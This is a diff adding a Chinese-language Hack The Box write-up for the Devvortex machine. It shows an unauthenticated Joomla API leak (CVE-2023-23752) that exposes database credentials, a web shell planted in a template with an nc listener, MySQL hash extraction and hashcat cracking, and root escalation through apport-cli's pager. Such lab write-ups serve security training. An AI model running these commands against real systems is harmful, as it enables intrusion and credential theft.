@@ -1,0 +1,151 @@
+---
+title: "HTB Devvortex 靶机攻略"
+date: "2024-03-15"
+category: "HTB"
+tags: ["Joomla", "CVE", "MySQL", "Easy"]
+excerpt: "通过 Joomla 信息泄露获取凭据，利用 CVE-2023-23752 突破边界，最终借助 apport-cli 提权至 root。"
+published: true
+---
+
+## 信息收集
+
+### 端口扫描
+
+首先对目标进行全端口扫描：
+
+```bash
+nmap -sC -sV -oN nmap/devvortex.txt 10.10.11.242
+```
+
+扫描结果如下：
+
+```
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu
+80/tcp open  http    nginx 1.18.0 (Ubuntu)
+|_http-title: Did not follow redirect to http://devvortex.htb/
+```
+
+将域名添加到 hosts 文件：
+
+```bash
+echo "10.10.11.242 devvortex.htb" | sudo tee -a /etc/hosts
+```
+
+### 子域名枚举
+
+使用 gobuster 进行子域名爆破：
+
+```bash
+gobuster vhost -u http://devvortex.htb -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt --append-domain
+```
+
+发现子域名 `dev.devvortex.htb`，同样添加到 hosts。
+
+## 漏洞利用
+
+### CVE-2023-23752 — Joomla 信息泄露
+
+访问 `dev.devvortex.htb` 发现运行的是 **Joomla CMS**。通过 CVE-2023-23752，可以未授权访问 API 端点获取敏感信息：
+
+```bash
+curl -s http://dev.devvortex.htb/api/index.php/v1/config/application?public=true | jq .
+```
+
+```json
+{
+  "data": [
+    {
+      "attributes": {
+        "user": "lewis",
+        "password": "P4ntherg0t1n5r3c0n##",
+        "db": "joomla",
+        "dbtype": "mysqli",
+        "host": "localhost"
+      }
+    }
+  ]
+}
+```
+
+> 获取到数据库凭据：`lewis:P4ntherg0t1n5r3c0n##`
+
+### 登录后台
+
+使用获取到的凭据登录 Joomla 管理后台 `/administrator`，成功进入。
+
+### 获取 Shell
+
+在 Joomla 后台，通过修改模板文件注入 PHP WebShell：
+
+1. 进入 **System → Templates → Site Templates**
+2. 编辑 `error.php`，注入反弹 Shell 代码
+3. 本地监听：
+
+```bash
+nc -lvnp 4444
+```
+
+4. 访问一个不存在的页面触发 error.php，获得 Shell
+
+## 权限提升
+
+### 横向移动：数据库凭据
+
+利用之前获取的数据库凭据，查询用户表：
+
+```bash
+mysql -u lewis -p'P4ntherg0t1n5r3c0n##' -D joomla -e "SELECT username, password FROM sd4fg_users;"
+```
+
+```
++----------+--------------------------------------------------------------+
+| username | password                                                     |
++----------+--------------------------------------------------------------+
+| lewis    | $2y$10$6V52x.SD8Xc7hNlVwUe...                               |
+| logan    | $2y$10$IT4k5kmSGvHSO9d6M/1w0eYiB5Ne9XzArQRFJTGThNiy/yBtkIj12 |
++----------+--------------------------------------------------------------+
+```
+
+### 破解哈希
+
+```bash
+hashcat -m 3200 logan_hash.txt /usr/share/wordlists/rockyou.txt
+```
+
+成功破解 logan 的密码，通过 SSH 登录获取 user flag。
+
+### 提权至 Root
+
+检查 sudo 权限：
+
+```bash
+sudo -l
+```
+
+```
+User logan may run the following commands:
+    (ALL : ALL) /usr/bin/apport-cli
+```
+
+利用 `apport-cli` 的 `less` pager 提权（CVE-2023-1326）：
+
+```bash
+sudo /usr/bin/apport-cli --file-bug
+# 选择任意进程 → 按 V 查看报告 → 在 less 中输入 !/bin/bash
+```
+
+成功获取 root Shell，拿到 root flag。
+
+---
+
+## 总结
+
+| 阶段 | 技术点 |
+|------|--------|
+| 信息收集 | Nmap、子域名枚举 |
+| 初始访问 | CVE-2023-23752（Joomla 未授权 API） |
+| 横向移动 | MySQL 凭据提取、Hashcat 破解 |
+| 权限提升 | apport-cli less pager 逃逸 |
+
+> 善攻者，动于九天之上；善守者，藏于九地之下。
